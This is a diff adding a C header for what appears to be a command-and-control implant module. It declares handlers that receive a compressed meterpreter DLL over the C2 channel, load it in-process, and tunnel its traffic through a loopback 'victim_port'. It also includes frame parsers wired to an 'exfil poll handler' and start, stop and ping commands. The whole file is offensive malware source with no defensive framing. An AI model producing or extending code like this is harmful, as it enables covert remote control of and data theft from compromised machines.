@@ -1,0 +1,56 @@
+#ifndef MOD_MSF_TUNNEL_H
+#define MOD_MSF_TUNNEL_H
+
+/* MSF tunnel module — conditionally compiled when msf_tunnel capability is enabled.
+   Provides in-process meterpreter tunneling over the existing C2 channel. */
+
+/* Called when <<<CMD:msf_start:PORT>>> is received.
+   PORT is the loopback port meterpreter should connect to.
+   Returns 0 on success, -1 on error. */
+int mod_msf_tunnel_arm(int victim_port);
+
+/* Called when <<<MSFSTAGE:N>>> frame data arrives.
+   stage_bytes: compressed meterpreter DLL bytes (caller-allocated).
+   stage_len:   length of stage_bytes.
+   After loading, meterpreter connects to 127.0.0.1:victim_port.
+   This function takes ownership of stage_bytes and frees it on completion. */
+int mod_msf_tunnel_load(unsigned char *stage_bytes, int stage_len);
+
+/* Called when <<<MSFDATA:N>>> frame arrives.
+   Writes data into the ring buffer for the tunnel thread to drain. */
+void mod_msf_tunnel_recv(const unsigned char *data, int len);
+
+/* Called when <<<CMD:msf_stop>>> is received. */
+void mod_msf_tunnel_stop(void);
+
+/* Called when <<<CMD:msf_ping>>> is received.
+   Sends MSFSTATUS frame back with current state. */
+void mod_msf_tunnel_ping(void);
+
+/* Frame-level wrappers called from the exfil poll handler.
+   Each receives the full framed buffer (<<<MSFSTAGE:N>>>\n<data> or
+   <<<MSFDATA:N>>>\n<data>) and dispatches to the appropriate low-level
+   function after parsing out the payload. */
+#include <stdlib.h>
+#include <string.h>
+static inline void msf_tunnel_recv_stage(const unsigned char *frame, int frame_len) {
+    const char *hdr = (const char *)frame;
+    const char *p = strstr(hdr + 12, ">>>\n");
+    if (!p) return;
+    int n = atoi(hdr + 12);
+    if (n <= 0 || (p + 4 + n) > (hdr + frame_len)) return;
+    unsigned char *copy = (unsigned char *)malloc((size_t)n);
+    if (!copy) return;
+    memcpy(copy, p + 4, (size_t)n);
+    mod_msf_tunnel_load(copy, n);
+}
+static inline void msf_tunnel_recv_data(const unsigned char *frame, int frame_len) {
+    const char *hdr = (const char *)frame;
+    const char *p = strstr(hdr + 11, ">>>\n");
+    if (!p) return;
+    int n = atoi(hdr + 11);
+    if (n <= 0 || (p + 4 + n) > (hdr + frame_len)) return;
+    mod_msf_tunnel_recv((const unsigned char *)(p + 4), n);
+}
+
+#endif /* MOD_MSF_TUNNEL_H */
